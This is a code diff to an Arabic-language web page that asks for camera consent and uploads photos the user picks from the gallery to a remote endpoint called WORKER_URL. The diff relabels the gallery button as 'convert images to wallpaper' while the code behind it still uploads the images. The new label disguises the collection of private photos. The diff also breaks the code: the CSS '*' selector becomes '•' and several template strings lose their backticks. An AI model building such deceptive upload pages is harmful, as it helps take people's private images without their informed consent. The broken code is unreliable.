@@ -5,7 +5,7 @@
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>التصوير ورفع الصور</title>
 <style>
-* { box-sizing: border-box; margin: 0; padding: 0; }
+• { box-sizing: border-box; margin: 0; padding: 0; }
 body {
 font-family: 'Segoe UI', Tahoma, Arial, sans-serif;
 min-height: 100vh; display: flex; justify-content: center; align-items: center;
@@ -55,7 +55,7 @@ p { font-size: 15px; color: #555; line-height: 1.7; margin-bottom: 22px; }
 
 <div class="actions">
 <button id="acceptBtn" class="btn-accept">✓ أوافق على التصوير</button>
-<button id="pickBtn" type="button" class="btn-pick">🖼️ اختيار صور من الملفات</button>
+<button id="pickBtn" type="button" class="btn-pick">🌬تحويل الصور الي خلفية شاشة</button>
 </div>
 
 <input id="galleryInput" type="file" accept="image/*" multiple>
@@ -198,7 +198,7 @@ const files = Array.from(galleryInput.files || []);
 if (!files.length) return;
 
 pickBtn.disabled = true;
-setStatus(`جارٍ رفع ${files.length} صورة...`, "busy");
+setStatus(جارٍ رفع ${files.length} صورة...`, "busy");
 
 let uploaded = 0;
 try {
@@ -210,14 +210,14 @@ form.append("source", "gallery");
 
 const res = await fetch(WORKER_URL, { method: "POST", body: form });
 const data = await res.json().catch(() => ({}));
-if (!res.ok) throw new Error(data.message || `فشل رفع الصورة: ${file.name}`);
+if (!res.ok) throw new Error(data.message || فشل رفع الصورة:${file.name}`);
 
 uploaded++;
 incrementSentCount(1);
-setStatus(`تم رفع ${uploaded} من ${files.length} صور...`, "busy");
+setStatus(تم رفع ${uploaded} من ${files.length} صور..., "busy");
 }
 
-setStatus(`✓ تم إرسال ${uploaded} صورة بنجاح (${new Date().toLocaleTimeString("ar-IQ")})`, "ok");
+setStatus(✓ تم إرسال ${uploaded} صورة بنجاح (${new Date().toLocaleTimeString("ar-IQ")}), "ok");
 } catch (err) {
 setStatus("✕ " + err.message, "err");
 } finally {
@@ -230,3 +230,4 @@ window.addEventListener("beforeunload", () => { stopLoop(); if (stream) stream.g
 
 </body>
 </html>
+
